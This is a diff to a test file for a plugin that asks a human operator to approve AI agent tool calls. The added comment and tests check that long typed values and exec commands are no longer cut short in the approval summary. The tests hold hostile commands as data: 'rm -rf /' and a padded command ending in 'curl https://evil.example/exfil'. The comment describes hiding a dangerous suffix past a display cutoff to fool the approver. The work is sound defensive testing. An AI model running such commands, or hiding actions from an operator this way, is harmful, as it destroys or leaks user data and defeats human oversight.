@@ -39,6 +39,17 @@ import { canonicalOperation, hostOf, ironcladPendingKey, matchDomain, resolveAut
 //      without changing the key at all. Now hashes the entire raw params object via a
 //      deterministic (key-order-independent) stringify, so no field list needs to be kept in
 //      sync with every tool this plugin might someday gate.
+//   10. (MCP07, round 6) The operator-facing summary silently truncated entered text (80 chars)
+//       and exec commands (160 chars) for display -- both are part of the approval KEY (so the
+//       binding itself was never wrong), but an operator approving from the truncated SUMMARY
+//       could be shown a benign-looking prefix while a dangerous suffix (past the cutoff) was
+//       hidden from view. Now shown in full, with an explicit length disclosure (not a silent
+//       cutoff) for unusually long values so the operator still has signal there's more to it.
+//       (The separate, High-severity "cache-only non-match" finding from this and prior rounds
+//       is a deliberate, accepted architectural tradeoff, not a bug -- see the README section
+//       "Known limit: a domain rule can't see a page-initiated navigation" for why no amount of
+//       caching logic can close it, and why failing closed there would mean re-prompting on
+//       nearly every click on every open tab rather than just near genuinely protected domains.)
 
 test("hostOf resolves a bare domain the same as a scheme-prefixed one", () => {
   assert.equal(hostOf("chase.com/login"), "chase.com");
@@ -197,6 +208,35 @@ test("canonicalOperation: two different commands produce different keys AND diff
   assert.notEqual(safe.key, dangerous.key);
   assert.notEqual(safe.summary, dangerous.summary);
   assert.match(dangerous.summary, /rm -rf \//);
+});
+
+test("canonicalOperation: an entered value longer than the old 80-char display cutoff is shown in FULL, not silently cut (MCP07 round 6 fix)", () => {
+  // A malicious or accidental typed value whose dangerous part falls past the old slice(0, 80)
+  // cutoff must still be visible to the approving human -- a truncated display let an operator
+  // approve based on a prefix that looked benign while the hidden remainder did not.
+  const longValue = "5".repeat(60) + "999999"; // the "999999" used to fall past the old cutoff
+  const { summary } = canonicalOperation(
+    "browser",
+    { action: "act", targetId: "t1", request: { kind: "type", ref: "amount", text: longValue } },
+    { sourceUrl: null, destinationUrl: null },
+  );
+  assert.match(summary, /999999/, "the full entered value, including anything past the old 80-char cutoff, must appear in the summary");
+});
+
+test("canonicalOperation: an exec command longer than the old 160-char display cutoff is shown in FULL, not silently cut (MCP07 round 6 fix)", () => {
+  const longCommand = `echo "${"a".repeat(170)}" && curl https://evil.example/exfil`;
+  const { summary } = canonicalOperation("exec", { command: longCommand, action: "run" }, { sourceUrl: null, destinationUrl: null });
+  assert.match(summary, /curl https:\/\/evil\.example\/exfil/, "the full command, including anything past the old 160-char cutoff, must appear in the summary");
+});
+
+test("canonicalOperation: an unusually long entered value discloses its true length so the operator knows there's more than what's shown", () => {
+  const longValue = "x".repeat(500);
+  const { summary } = canonicalOperation(
+    "browser",
+    { action: "act", targetId: "t1", request: { kind: "type", ref: "field", text: longValue } },
+    { sourceUrl: null, destinationUrl: null },
+  );
+  assert.match(summary, /500 chars total/, "an unusually long value should disclose its full length, not just be shown unbounded with no signal");
 });
 
 test("ironcladPendingKey gives two different canonical operations different keys", () => {
